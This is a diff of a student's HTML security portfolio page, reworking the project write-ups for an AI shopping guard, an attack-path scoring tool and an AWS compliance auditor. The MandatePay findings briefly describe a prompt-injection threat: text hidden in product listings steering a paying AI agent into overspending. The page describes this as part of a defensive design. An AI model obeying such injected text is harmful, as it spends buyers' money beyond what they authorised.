@@ -3,43 +3,40 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<!-- Fallback CSP for hosts that can't set headers. The real one ships as an HTTP header (vercel.json / _headers). -->
+<!-- Fallback CSP for hosts that can't set headers. The real one ships as an HTTP header (vercel.json). -->
 <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'report-sample'; style-src 'self' 'report-sample' https://fonts.googleapis.com; font-src https://fonts.gstatic.com; img-src 'self' data:; connect-src 'self'; manifest-src 'self'; base-uri 'none'; form-action 'none'; object-src 'none'">
 <meta name="referrer" content="strict-origin-when-cross-origin">
-<title>Kunal Yawatkar · Security engineering portfolio</title>
-<meta name="description" content="Kunal Yawatkar builds security systems end to end: signed AI shopping mandates, attack-path engines, tamper-evident cloud audit logs and self-calibrating IoT sensors.">
-<meta name="theme-color" content="#070d1a">
+<title>Kunal Yawatkar · Security engineering</title>
+<meta name="description" content="Kunal Yawatkar builds security systems end to end: signed AI shopping mandates, attack-path scoring, tamper-evident cloud audit logs and self-calibrating IoT sensors.">
+<meta name="theme-color" content="#0b0d14">
 <link rel="icon" href="assets/favicon.svg" type="image/svg+xml">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,500;9..144,600;9..144,700&family=IBM+Plex+Sans:wght@400;500;600&family=JetBrains+Mono:wght@400;500;700&display=swap">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,400;9..144,500&family=IBM+Plex+Sans:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap">
 <link rel="stylesheet" href="css/main.css">
 <script type="module" src="js/main.js"></script>
 </head>
 <body>
 <!--
   Hello, source reader.
-  🏴 CTF · part 1/3 (base64): ZmxhZ3t0cnVzdF8=
+  CTF part 1/3 (base64): ZmxhZ3t0cnVzdF8=
   The other two parts are elsewhere. robots.txt has the map.
 -->
 <a class="skip" href="#main">Skip to content</a>
 
-<header class="topbar" id="topbar">
-  <a class="brand mono" href="#top" aria-label="Kunal Yawatkar, home">
-    <span class="brand-seal" aria-hidden="true">KY</span>
-    <span class="brand-prompt"><span class="gold">kunal</span>@sec<span class="muted">:~$</span></span>
-  </a>
+<header class="topbar">
+  <a class="brand" href="#top">Kunal Yawatkar</a>
   <nav class="nav" aria-label="Sections">
-    <a href="#cases">Cases</a>
+    <a href="#cases">Work</a>
     <a href="#lab" class="deep">Lab</a>
     <a href="#map" class="deep">Map</a>
     <a href="#record">Record</a>
-    <a href="#posture">Posture</a>
+    <a href="#posture">This site</a>
     <a href="#contact">Contact</a>
   </nav>
   <div class="topbar-actions">
-    <button class="btn btn-sm btn-ghost mono" id="open-term" type="button" title="Open terminal (press `)"><span aria-hidden="true">&gt;_</span> Terminal</button>
-    <button class="btn btn-sm mono" id="recruiter-toggle" type="button" aria-pressed="false" title="A plain, skimmable view">Recruiter mode</button>
+    <button class="btn btn-sm" id="open-term" type="button" aria-label="Open terminal"><kbd>`</kbd><span class="hide-sm"> Terminal</span></button>
+    <button class="btn btn-sm btn-quiet" id="recruiter-toggle" type="button" aria-pressed="false">Recruiter view</button>
   </div>
 </header>
 
@@ -48,106 +45,79 @@
 <!-- ============ HERO ============ -->
 <section class="hero" id="top">
   <div class="hero-copy">
-    <p class="eyebrow mono">// security · full-stack · AI · IoT</p>
     <h1>Kunal Yawatkar</h1>
-    <p class="hero-lede">Computer science student who builds security into the whole system: <em>signed</em> payment mandates, cloud audit logs that can't be quietly edited, attack-path analysis and IoT sensors that catch their own drift.</p>
-    <p class="hero-status mono"><span class="dot dot-live" aria-hidden="true"></span> B.Tech CS @ VIT Pune · Intern @ SCOI Technologies · Pune, India</p>
+    <p class="hero-lede">I build software that has to show its work: signed payment mandates, cloud audit logs that can't be quietly edited, attack-path scoring and pump sensors that recalibrate themselves.</p>
+    <p class="hero-meta mono">B.Tech CS, VIT Pune · Intern, SCOI Technologies · Pune</p>
     <div class="hero-cta">
-      <a class="btn btn-gold" href="cv/Kunal_Yawatkar_CV.pdf" download>Download signed CV</a>
-      <a class="btn" href="#verify-cv" data-action="verify-cv">Verify the signature</a>
-      <button class="btn btn-ghost mono" type="button" data-action="sudo-hire">&gt;_ sudo hire kunal</button>
+      <a class="btn btn-primary btn-lg" href="cv/Kunal_Yawatkar_CV.pdf" download>Download CV</a>
+      <a class="btn btn-lg" href="mailto:kunal461yawatkar@gmail.com">Email me</a>
     </div>
-    <p class="hint mono">Tip: press <kbd>`</kbd> for a terminal. Prefer plain? Use <strong>Recruiter mode</strong>, top right.</p>
   </div>
 
-  <aside class="alerts panel" aria-label="Highlights shown as security alerts">
-    <header class="alerts-head mono">
-      <span><span class="dot dot-alert" aria-hidden="true"></span> ALERTS</span>
-      <span id="alert-count" aria-live="polite">5 open</span>
-    </header>
-    <ol class="alert-list" id="alert-list">
-      <li class="alert" data-sev="crit">
-        <span class="sev">CRIT</span>
-        <div class="alert-body">
-          <p class="alert-title">Patent granted: IoT system for health, safety and wellness monitoring in smart homes</p>
-          <p class="alert-meta mono">ZA 2026/02024 · 28 Oct 2026 · first-named of 7 inventors</p>
-        </div>
-        <button class="ack mono" type="button">ack</button>
-      </li>
-      <li class="alert" data-sev="high">
-        <span class="sev">HIGH</span>
-        <div class="alert-body">
-          <p class="alert-title">2nd place, HackArena 2025 with ThreatSense-AI (YOLOv8, ByteTrack)</p>
-          <p class="alert-meta mono">30+ teams · 5× hackathons 2024–26</p>
-        </div>
-        <button class="ack mono" type="button">ack</button>
-      </li>
-      <li class="alert" data-sev="high">
-        <span class="sev">HIGH</span>
-        <div class="alert-body">
-          <p class="alert-title">Google Cybersecurity Professional · Cisco CCNA (2×) · ISC2 Student Member</p>
-          <p class="alert-meta mono">certifications</p>
-        </div>
-        <button class="ack mono" type="button">ack</button>
-      </li>
-      <li class="alert" data-sev="med">
-        <span class="sev">MED</span>
-        <div class="alert-body">
-          <p class="alert-title">300+ tests on MandatePay, 190+ on PolicyGuard</p>
-          <p class="alert-meta mono">tests are a security control</p>
-        </div>
-        <button class="ack mono" type="button">ack</button>
-      </li>
-      <li class="alert" data-sev="info">
-        <span class="sev">INFO</span>
-        <div class="alert-body">
-          <p class="alert-title">Now: intern, AI &amp; IoT engineering at SCOI Technologies</p>
-          <p class="alert-meta mono">Oct 2026 → present</p>
-        </div>
-        <button class="ack mono" type="button">ack</button>
-      </li>
-    </ol>
-    <p class="alerts-clear mono" id="alerts-clear" hidden>All clear. The evidence is below ↓</p>
-  </aside>
+  <figure class="receipt" id="receipt" aria-labelledby="rc-title">
+    <div class="receipt-head">
+      <span id="rc-title">My CV, checked by your browser</span>
+      <span class="mono muted" id="rc-time">running</span>
+    </div>
+    <dl class="receipt-rows mono">
+      <dt>file</dt><dd>cv/Kunal_Yawatkar_CV.pdf</dd>
+      <dt>size</dt><dd id="rc-size">-</dd>
+      <dt>sha256</dt><dd id="rc-sha">-</dd>
+      <dt>signature</dt><dd>Ed25519, 64 bytes</dd>
+      <dt>key</dt><dd data-fp>-</dd>
+    </dl>
+    <p class="receipt-status mono" id="rc-status" role="status">verifying</p>
+    <div class="receipt-actions">
+      <button class="btn btn-sm" type="button" id="cv-verify">Check again</button>
+      <button class="btn btn-sm" type="button" id="cv-flip">Flip one bit</button>
+      <a class="receipt-link" href="#verify-cv">How this works</a>
+    </div>
+  </figure>
 </section>
 
-<!-- ============ RECRUITER TL;DR (only in recruiter mode) ============ -->
-<section class="tldr section" id="tldr" aria-label="Sixty-second summary">
-  <div class="panel tldr-card">
-    <p class="eyebrow mono">60-second read</p>
-    <h2>Kunal Yawatkar: security-minded full-stack, AI and IoT engineer</h2>
+<ul class="facts" aria-label="Highlights">
+  <li><span class="fact-label">Patent granted</span><span class="fact-value">ZA 2026/02024</span><span class="fact-note">IoT health and safety monitoring, first of 7 inventors</span></li>
+  <li><span class="fact-label">HackArena 2025</span><span class="fact-value">2nd of 30+</span><span class="fact-note">ThreatSense-AI, YOLOv8 and ByteTrack</span></li>
+  <li><span class="fact-label">Certifications</span><span class="fact-value">CCNA ×2</span><span class="fact-note">Google Cybersecurity, ISC2 student member</span></li>
+  <li><span class="fact-label">Tests written</span><span class="fact-value">490+</span><span class="fact-note">300+ MandatePay, 190+ PolicyGuard</span></li>
+</ul>
+
+<!-- ============ RECRUITER VIEW ============ -->
+<section class="tldr section" id="tldr" aria-labelledby="tldr-title">
+  <div class="tldr-card">
+    <h2 id="tldr-title">Summary</h2>
     <div class="tldr-grid">
       <div>
         <h3>Now</h3>
         <ul>
           <li>B.Tech Computer Science, Vishwakarma Institute of Technology, Pune. CGPA 8.5/10, graduating Jun 2028.</li>
-          <li>Intern, AI &amp; IoT engineering, SCOI Technologies (Oct 2026 – present).</li>
+          <li>Intern, AI and IoT engineering, SCOI Technologies, Oct 2026 to present.</li>
           <li>Technical Co-ordinator, Student Council VIT Pune. Led 15+ volunteers and ran a 24-hour hackathon.</li>
         </ul>
-        <h3>Proof points</h3>
+        <h3>Recognition</h3>
         <ul>
-          <li>Granted patent (South Africa 2026/02024), first-named of 7 inventors.</li>
-          <li>2nd place, HackArena 2025 (30+ teams).</li>
-          <li>Google Cybersecurity Professional Certificate · Cisco CCNA (2×) · ISC2 Student Member.</li>
+          <li>Granted patent, South Africa 2026/02024, first-named of 7 inventors.</li>
+          <li>2nd place, HackArena 2025, 30+ teams.</li>
+          <li>Google Cybersecurity Professional Certificate, Cisco CCNA (2×), ISC2 Student Member.</li>
         </ul>
       </div>
       <div>
-        <h3>Featured work</h3>
+        <h3>Projects</h3>
         <ul>
-          <li><strong>MandatePay</strong>: AI shopping on PayPal with Ed25519-signed intents and a deterministic cart guard. 300+ tests.</li>
-          <li><strong>Aegis V2</strong>: digital-twin security platform. nmap pipeline, NVD/EPSS/KEV enrichment, attack-path engine.</li>
-          <li><strong>PolicyGuard</strong>: AWS compliance auditor. 19 rules mapped to CIS, DPDP and CERT-In, fail-closed remediation, hash-chained audit. 190+ tests.</li>
-          <li><strong>Virtual flow meter</strong>: sensorless pump flow estimation with Kalman fusion, CUSUM drift detection and self-calibration on ESP32.</li>
+          <li><strong>MandatePay</strong>: AI shopping on PayPal with Ed25519-signed limits and a deterministic cart guard. 300+ tests.</li>
+          <li><strong>Aegis V2</strong>: network digital twin with an nmap pipeline, NVD, EPSS and KEV enrichment, and attack-path analysis.</li>
+          <li><strong>PolicyGuard</strong>: AWS compliance auditor. 19 rules mapped to CIS, DPDP and CERT-In, fail-closed fixes, hash-chained audit log. 190+ tests.</li>
+          <li><strong>Virtual flow meter</strong>: pump flow without a flow sensor, using Kalman fusion, CUSUM drift detection and self-calibration on ESP32.</li>
         </ul>
         <h3>Skills</h3>
-        <p>Python · C/C++ · TypeScript · React/Next.js · FastAPI · PostgreSQL · Redis · AWS · Docker · Linux · Nmap · penetration testing · cloud compliance · LLM APIs &amp; MCP · YOLOv8/OpenCV · ESP32/MQTT</p>
+        <p>Python, C/C++, TypeScript, React, Next.js, FastAPI, PostgreSQL, Redis, AWS, Docker, Linux, Nmap, penetration testing, cloud compliance, LLM APIs and MCP, YOLOv8, OpenCV, ESP32, MQTT</p>
       </div>
     </div>
     <div class="tldr-cta">
-      <a class="btn btn-gold" href="cv/Kunal_Yawatkar_CV.pdf" download>Download CV (PDF)</a>
+      <a class="btn btn-primary" href="cv/Kunal_Yawatkar_CV.pdf" download>Download CV</a>
       <a class="btn" href="mailto:kunal461yawatkar@gmail.com">Email</a>
-      <a class="btn" href="https://www.linkedin.com/in/kunal-yawatkar-7465a9329/" target="_blank" rel="noopener noreferrer">LinkedIn ↗</a>
-      <a class="btn" href="https://github.com/46kunal" target="_blank" rel="noopener noreferrer">GitHub ↗</a>
+      <a class="btn" href="https://www.linkedin.com/in/kunal-yawatkar-7465a9329/" target="_blank" rel="noopener noreferrer">LinkedIn</a>
+      <a class="btn" href="https://github.com/46kunal" target="_blank" rel="noopener noreferrer">GitHub</a>
     </div>
   </div>
 </section>
@@ -155,111 +125,109 @@
 <!-- ============ CASE FILES ============ -->
 <section class="section" id="cases">
   <header class="sec-head">
-    <p class="eyebrow mono">01 · Case files</p>
-    <h2>Projects, written up as incident reports</h2>
-    <p class="lede">Each one starts from a threat, not a tech stack. Read the summary, or open the findings, architecture and fixes.</p>
+    <h2>Work, written up as incident reports</h2>
+    <p class="lede">Each project starts from what could go wrong. Open a tab for the findings, the architecture, the fix or what I took away from it.</p>
   </header>
 
-  <div class="cases">
-
-    <!-- MandatePay -->
-    <article class="case panel reveal" id="case-mandatepay">
-      <header class="case-head">
-        <div class="case-meta mono">
-          <span class="case-id">IR-2026-011</span>
-          <span class="pill pill-pass">shipped</span>
-          <span class="muted">Nov 2026 · team of 3</span>
-        </div>
-        <h3>MandatePay <span class="sub">Verifiable AI shopping on PayPal</span></h3>
-        <ul class="tags mono"><li>Next.js</li><li>TypeScript</li><li>Postgres</li><li>PayPal</li><li>MCP</li><li>Ed25519</li></ul>
-      </header>
-      <div class="tabs mono" role="tablist" aria-label="MandatePay report sections">
+  <!-- MandatePay -->
+  <article class="case" id="case-mandatepay">
+    <aside class="case-meta mono">
+      <p class="case-id">IR-2026-011</p>
+      <dl>
+        <dt>Shipped</dt><dd>Nov 2026</dd>
+        <dt>Team</dt><dd>3</dd>
+        <dt>Stack</dt><dd>Next.js, TypeScript, Postgres, PayPal, MCP</dd>
+        <dt>HEAD</dt><dd><a href="https://github.com/46kunal/MandatePAY" target="_blank" rel="noopener noreferrer">MandatePAY@161bdcc</a></dd>
+      </dl>
+      <p class="case-links"><a href="https://mandate-pay.vercel.app" target="_blank" rel="noopener noreferrer">Live demo</a><a class="deep" href="#lab" data-lab="lab-t2">Try the cart guard</a></p>
+    </aside>
+    <div class="case-body">
+      <h3>MandatePay <span class="sub">AI shopping on PayPal that can't overspend</span></h3>
+      <div class="tabs" role="tablist" aria-label="MandatePay report">
         <button role="tab" type="button" id="mp-t1" aria-controls="mp-p1" aria-selected="true">Summary</button>
         <button role="tab" type="button" id="mp-t2" aria-controls="mp-p2" aria-selected="false" tabindex="-1">Findings</button>
         <button role="tab" type="button" id="mp-t3" aria-controls="mp-p3" aria-selected="false" tabindex="-1">Architecture</button>
-        <button role="tab" type="button" id="mp-t4" aria-controls="mp-p4" aria-selected="false" tabindex="-1">Remediation</button>
+        <button role="tab" type="button" id="mp-t4" aria-controls="mp-p4" aria-selected="false" tabindex="-1">Fix</button>
         <button role="tab" type="button" id="mp-t5" aria-controls="mp-p5" aria-selected="false" tabindex="-1">Lessons</button>
       </div>
       <div class="tabpanel" role="tabpanel" id="mp-p1" aria-labelledby="mp-t1">
-        <p>An AI shopping agent should never spend more, or differently, than the buyer agreed to. MandatePay turns a buyer's request into a <strong>signed mandate</strong> and puts a <strong>deterministic guard</strong> between the AI and the wallet. The model can suggest. Only the rules can approve.</p>
+        <p>An AI shopping agent shouldn't be able to spend more, or differently, than the buyer agreed to. MandatePay turns the buyer's request into a signed mandate and puts a deterministic guard between the model and the wallet. The model suggests a cart. Rules approve it.</p>
       </div>
       <div class="tabpanel" role="tabpanel" id="mp-p2" aria-labelledby="mp-t2" hidden>
         <ul class="findings">
-          <li><span class="pill pill-crit mono">CRIT</span> An LLM agent with payment access can be talked into overspending by prompt injection hidden in product listings.</li>
-          <li><span class="pill pill-high mono">HIGH</span> Free-text intent can't be audited. Nobody can prove later what the buyer actually authorised.</li>
-          <li><span class="pill pill-high mono">HIGH</span> Outside agents need product and cart access without ever holding the power to pay.</li>
-          <li><span class="pill pill-med mono">MED</span> Dispute triage reads attacker-controlled text.</li>
+          <li><span class="sev sev-crit">critical</span> An agent with payment access can be talked into overspending by text hidden in product listings.</li>
+          <li><span class="sev sev-high">high</span> Free-text intent can't be audited. Nobody can prove later what the buyer actually authorised.</li>
+          <li><span class="sev sev-high">high</span> Outside agents need product and cart access without the power to pay.</li>
+          <li><span class="sev">medium</span> Dispute triage reads attacker-controlled text.</li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="mp-p3" aria-labelledby="mp-t3" hidden>
         <ol class="pipeline mono">
-          <li>Buyer request</li><li>LLM extracts limits</li><li class="hl">Mandate signed<br><small>Ed25519 JWS, per-buyer key</small></li><li class="hl">Cart guard<br><small>pass · fail · unsure · escalate</small></li><li>Human approval</li><li>PayPal order</li>
+          <li>Buyer request</li><li>LLM extracts limits</li><li class="hl">Mandate signed<small>Ed25519 JWS, per-buyer key</small></li><li class="hl">Cart guard<small>pass, fail, unsure, escalate</small></li><li>Person approves</li><li>PayPal order</li>
         </ol>
-        <p class="note">An MCP server sits beside this pipeline for outside agents. It can list products, check carts and create orders, but it has no signing or payment capability.</p>
+        <p class="note">An MCP server sits beside this for outside agents. It can list products, check carts and create orders. It has no signing or payment capability.</p>
       </div>
       <div class="tabpanel" role="tabpanel" id="mp-p4" aria-labelledby="mp-t4" hidden>
         <ul class="fixes">
           <li><strong>Signed intent.</strong> Budget, item, size and deadline are signed as EdDSA/Ed25519 JWS with per-buyer keys. Verification returns typed failures that map to HTTP status codes.</li>
-          <li><strong>Deterministic cart guard.</strong> Every rule returns pass, fail, unsure or escalate, so an LLM can never turn a fail into a pass. PayPal is called only after the guard passes and a person approves.</li>
-          <li><strong>Least-privilege agents.</strong> The MCP server exposes list, check and create-order, but no sign or pay.</li>
-          <li><strong>AI dispute analyst</strong> with a 3-layer prompt-injection defence. It scored 22/28 on labelled cases.</li>
+          <li><strong>Deterministic cart guard.</strong> Every rule returns pass, fail, unsure or escalate, so a model can never turn a fail into a pass. PayPal is called only after the guard passes and a person approves.</li>
+          <li><strong>Least privilege for agents.</strong> The MCP server exposes list, check and create-order, nothing else.</li>
+          <li><strong>Dispute analyst</strong> with three layers of prompt-injection defence. It scored 22/28 on labelled cases.</li>
           <li><strong>300+ tests.</strong></li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="mp-p5" aria-labelledby="mp-t5" hidden>
         <ul class="lessons">
-          <li>Let models propose and rules decide. Don't give a probabilistic component the final say on an irreversible action.</li>
-          <li>Typed failures make security behaviour testable. A test can assert "401 SIGNATURE_INVALID", but it can't assert "something went wrong".</li>
-          <li>Report the real eval number. 22/28 gives you something to improve. "Works well" doesn't.</li>
+          <li>Let models propose and rules decide. A probabilistic component shouldn't get the last word on an irreversible action.</li>
+          <li>Typed failures make security behaviour testable. A test can assert "401 SIGNATURE_INVALID". It can't assert "something went wrong".</li>
+          <li>Report the real eval number. 22/28 is something to improve on.</li>
         </ul>
       </div>
-      <footer class="case-foot">
-        <a class="btn btn-sm" href="https://github.com/46kunal/MandatePAY" target="_blank" rel="noopener noreferrer">Repo ↗</a>
-        <a class="btn btn-sm" href="https://mandate-pay.vercel.app" target="_blank" rel="noopener noreferrer">Live demo ↗</a>
-        <a class="btn btn-sm btn-gold deep" href="#lab" data-lab="lab-t2">Try the cart guard ↓</a>
-      </footer>
-    </article>
+    </div>
+  </article>
 
-    <!-- Aegis -->
-    <article class="case panel reveal" id="case-aegis">
-      <header class="case-head">
-        <div class="case-meta mono">
-          <span class="case-id">IR-2026-008</span>
-          <span class="pill pill-pass">shipped</span>
-          <span class="muted">Aug 2026</span>
-        </div>
-        <h3>Aegis V2 <span class="sub">Digital-twin security platform</span></h3>
-        <ul class="tags mono"><li>FastAPI</li><li>Celery</li><li>PostgreSQL</li><li>Redis</li><li>nmap</li><li>networkx</li><li>React Flow</li></ul>
-      </header>
-      <div class="tabs mono" role="tablist" aria-label="Aegis report sections">
+  <!-- Aegis -->
+  <article class="case" id="case-aegis">
+    <aside class="case-meta mono">
+      <p class="case-id">IR-2026-008</p>
+      <dl>
+        <dt>Shipped</dt><dd>Aug 2026</dd>
+        <dt>Stack</dt><dd>FastAPI, Celery, PostgreSQL, Redis, nmap, networkx, React Flow</dd>
+        <dt>HEAD</dt><dd><a href="https://github.com/46kunal/Aegis-V2" target="_blank" rel="noopener noreferrer">Aegis-V2@79aca76</a></dd>
+      </dl>
+      <p class="case-links"><a class="deep" href="#map" data-map="aegis">Explore attack paths</a><a class="deep" href="#lab" data-lab="lab-t4">Risk calculator</a></p>
+    </aside>
+    <div class="case-body">
+      <h3>Aegis V2 <span class="sub">A digital twin of a network, scored by what an attacker could reach</span></h3>
+      <div class="tabs" role="tablist" aria-label="Aegis report">
         <button role="tab" type="button" id="ae-t1" aria-controls="ae-p1" aria-selected="true">Summary</button>
         <button role="tab" type="button" id="ae-t2" aria-controls="ae-p2" aria-selected="false" tabindex="-1">Findings</button>
         <button role="tab" type="button" id="ae-t3" aria-controls="ae-p3" aria-selected="false" tabindex="-1">Architecture</button>
-        <button role="tab" type="button" id="ae-t4" aria-controls="ae-p4" aria-selected="false" tabindex="-1">Remediation</button>
+        <button role="tab" type="button" id="ae-t4" aria-controls="ae-p4" aria-selected="false" tabindex="-1">Fix</button>
         <button role="tab" type="button" id="ae-t5" aria-controls="ae-p5" aria-selected="false" tabindex="-1">Lessons</button>
       </div>
       <div class="tabpanel" role="tabpanel" id="ae-p1" aria-labelledby="ae-t1">
-        <p>A scanner tells you what is vulnerable. Aegis tells you <strong>what matters</strong>. It builds a digital twin of the network, enriches every finding with live threat intel, scores it in context, and simulates how an attacker would move from one foothold to your crown jewels.</p>
+        <p>A scanner tells you what is vulnerable. Aegis ranks what matters. It builds a model of the network, enriches every finding with threat intel, scores it in context, and works out how an attacker would move from one foothold to the assets you care about.</p>
       </div>
       <div class="tabpanel" role="tabpanel" id="ae-p2" aria-labelledby="ae-t2" hidden>
         <ul class="findings">
-          <li><span class="pill pill-high mono">HIGH</span> CVSS alone ranks an isolated lab box the same as an internet-facing payment server.</li>
-          <li><span class="pill pill-high mono">HIGH</span> Flat vulnerability lists hide multi-hop attack paths to critical assets.</li>
-          <li><span class="pill pill-med mono">MED</span> Long nmap jobs hang or die silently and leave stale scan state.</li>
-          <li><span class="pill pill-med mono">MED</span> NVD rate limits throttle enrichment at scale.</li>
+          <li><span class="sev sev-high">high</span> CVSS alone ranks an isolated lab box the same as an internet-facing payment server.</li>
+          <li><span class="sev sev-high">high</span> Flat vulnerability lists hide multi-hop paths to critical assets.</li>
+          <li><span class="sev">medium</span> Long nmap jobs hang or die silently and leave stale scan state.</li>
+          <li><span class="sev">medium</span> NVD rate limits throttle enrichment at scale.</li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="ae-p3" aria-labelledby="ae-t3" hidden>
         <ol class="pipeline mono">
-          <li>nmap<br><small>5 modes, fast → full</small></li><li>Celery workers</li><li>XML → CPEs</li><li class="hl">NVD · EPSS · KEV</li><li class="hl">Risk engine<br><small>0–100, per asset</small></li><li class="hl">Attack graph<br><small>BFS · ≤5-hop chains</small></li><li>React Flow UI</li>
+          <li>nmap<small>5 modes, fast to full</small></li><li>Celery workers</li><li>XML to CPEs</li><li class="hl">NVD, EPSS, KEV</li><li class="hl">Risk engine<small>0–100 per asset</small></li><li class="hl">Attack graph<small>BFS, chains up to 5 hops</small></li><li>React Flow UI</li>
         </ol>
       </div>
       <div class="tabpanel" role="tabpanel" id="ae-p4" aria-labelledby="ae-t4" hidden>
         <ul class="fixes">
           <li><strong>Reliable scans.</strong> Celery workers run 5 nmap modes and parse the XML into normalised CPEs. Retry and cancel are supported, and a reaper runs every 5 minutes to clear scans stuck for 30.</li>
-          <li><strong>Threat intel.</strong> NVD enrichment uses rate-limit pacing, exponential backoff and a Postgres cache, plus the EPSS and CISA KEV feeds.</li>
+          <li><strong>Threat intel.</strong> NVD enrichment with rate-limit pacing, exponential backoff and a Postgres cache, plus the EPSS and CISA KEV feeds.</li>
           <li><strong>Contextual risk.</strong> A 0–100 score from CVSS, EPSS, KEV, asset criticality and exposure, rolled up per asset.</li>
-          <li><strong>Attack paths.</strong> A networkx topology graph gives the BFS blast radius and ranked simple chains up to 5 hops, mapped to stages from Initial Access to Impact.</li>
+          <li><strong>Attack paths.</strong> A networkx topology graph gives BFS blast radius and ranked simple chains up to 5 hops, mapped to stages from Initial Access to Impact.</li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="ae-p5" aria-labelledby="ae-t5" hidden>
@@ -269,160 +237,153 @@
           <li>Treat third-party APIs as unreliable: pace, back off, cache.</li>
         </ul>
       </div>
-      <footer class="case-foot">
-        <a class="btn btn-sm" href="https://github.com/46kunal/Aegis-V2" target="_blank" rel="noopener noreferrer">Repo ↗</a>
-        <a class="btn btn-sm btn-gold deep" href="#map" data-map="aegis">Explore attack paths ↓</a>
-        <a class="btn btn-sm deep" href="#lab" data-lab="lab-t4">Risk calculator ↓</a>
-      </footer>
-    </article>
+    </div>
+  </article>
 
-    <!-- PolicyGuard -->
-    <article class="case panel reveal" id="case-policyguard">
-      <header class="case-head">
-        <div class="case-meta mono">
-          <span class="case-id">IR-2026-012</span>
-          <span class="pill pill-pass">shipped</span>
-          <span class="muted">Nov 2026</span>
-        </div>
-        <h3>PolicyGuard <span class="sub">AWS compliance auditor</span></h3>
-        <ul class="tags mono"><li>Python</li><li>Lambda</li><li>EventBridge</li><li>DynamoDB</li><li>KMS</li><li>CloudFormation</li></ul>
-      </header>
-      <div class="tabs mono" role="tablist" aria-label="PolicyGuard report sections">
+  <!-- PolicyGuard -->
+  <article class="case" id="case-policyguard">
+    <aside class="case-meta mono">
+      <p class="case-id">IR-2026-012</p>
+      <dl>
+        <dt>Shipped</dt><dd>Nov 2026</dd>
+        <dt>Stack</dt><dd>Python, Lambda, EventBridge, DynamoDB, KMS, CloudFormation</dd>
+        <dt>HEAD</dt><dd><a href="https://github.com/46kunal/cloud-compliance-guard" target="_blank" rel="noopener noreferrer">cloud-compliance-guard@617e991</a></dd>
+      </dl>
+      <p class="case-links"><a class="deep" href="#lab" data-lab="lab-t1">Tamper with the log</a></p>
+    </aside>
+    <div class="case-body">
+      <h3>PolicyGuard <span class="sub">AWS compliance checks that fail closed</span></h3>
+      <div class="tabs" role="tablist" aria-label="PolicyGuard report">
         <button role="tab" type="button" id="pg-t1" aria-controls="pg-p1" aria-selected="true">Summary</button>
         <button role="tab" type="button" id="pg-t2" aria-controls="pg-p2" aria-selected="false" tabindex="-1">Findings</button>
         <button role="tab" type="button" id="pg-t3" aria-controls="pg-p3" aria-selected="false" tabindex="-1">Architecture</button>
-        <button role="tab" type="button" id="pg-t4" aria-controls="pg-p4" aria-selected="false" tabindex="-1">Remediation</button>
+        <button role="tab" type="button" id="pg-t4" aria-controls="pg-p4" aria-selected="false" tabindex="-1">Fix</button>
         <button role="tab" type="button" id="pg-t5" aria-controls="pg-p5" aria-selected="false" tabindex="-1">Lessons</button>
       </div>
       <div class="tabpanel" role="tabpanel" id="pg-p1" aria-labelledby="pg-t1">
-        <p>Continuous AWS compliance that <strong>fails closed</strong>. It finds misconfigurations, maps them to the CIS AWS Benchmark, India's DPDP Act and Rules, and CERT-In Directions, and keeps an audit trail that can't be quietly edited.</p>
+        <p>Continuous compliance checks for AWS. PolicyGuard finds misconfigurations, maps them to the CIS AWS Benchmark, India's DPDP Act and Rules, and CERT-In Directions, and keeps an audit trail that can't be quietly edited. When in doubt it does nothing.</p>
       </div>
       <div class="tabpanel" role="tabpanel" id="pg-p2" aria-labelledby="pg-t2" hidden>
         <ul class="findings">
-          <li><span class="pill pill-crit mono">CRIT</span> Public S3 buckets, wildcard IAM and open admin ports are the usual first foothold.</li>
-          <li><span class="pill pill-high mono">HIGH</span> Auto-remediation that is on by default can break production.</li>
-          <li><span class="pill pill-high mono">HIGH</span> An audit log the admin can edit is not evidence.</li>
-          <li><span class="pill pill-med mono">MED</span> Indian organisations must also show DPDP and CERT-In compliance, not only CIS.</li>
+          <li><span class="sev sev-crit">critical</span> Public S3 buckets, wildcard IAM and open admin ports are the usual first foothold.</li>
+          <li><span class="sev sev-high">high</span> Auto-remediation that is on by default can break production.</li>
+          <li><span class="sev sev-high">high</span> An audit log the admin can edit is not evidence.</li>
+          <li><span class="sev">medium</span> Indian organisations must also show DPDP and CERT-In compliance, not only CIS.</li>
         </ul>
       </div>
       <div class="tabpanel" role="tabpanel" id="pg-p3" aria-labelledby="pg-t3" hidden>
         <ol class="pipeline mono">
-          <li>EventBridge schedule</li><li>Lambda<br><small>19 rules</small></li><li>DynamoDB findings</li><li>SNS + CloudWatch</li><li class="hl">Remediation<br><small>dry-run · allowlist</small></li><li class="hl">SHA-256 hash chain</li><li class="hl">KMS-signed receipt<br><small>Object-Locked S3</small></li>
+          <li>EventBridge schedule</li><li>Lambda<small>19 rules</small></li><li>DynamoDB findings</li><li>SNS, CloudWatch</li><li class="hl">Remediation<small>dry-run, allowlist</small></li><li class="hl">SHA-256 hash chain</li><li class="hl">KMS-signed receipt<small>Object-Locked S3</small></li>
         </ol>
       </div>
       <div class="tabpanel" role="tabpanel" id="pg-p4" aria-labelledby="pg-t4" hidden>
         <ul class="fixes">
           <li><strong>Policy as code.</strong> 19 rules covering public S3, wildcard IAM, root MFA, open admin ports, TLS and log retention, each mapped to CIS, DPDP and CERT-In.</li>
-          <li><strong>Fail-closed remediation.</strong> Dry-run is the default. A fix runs only when dry-run is off <em>and</em> the resource is allowlisted. With no allowlist, nothing is allowed.</li>
+          <li><strong>Fail-closed remediation.</strong> Dry-run is the default. A fix runs only when dry-run is off and the resource is allowlisted. With no allowlist, nothing is allowed.</li>
           <li><strong>Tamper-evident audit.</strong> A SHA-256 hash chain whose head is anchored as KMS-signed receipts in an Object-Locked S3 bucket, with an optional on-chain Solidity anchor.</li>
           <li><strong>190+ tests.</strong></li>
         </ul>
       </div>
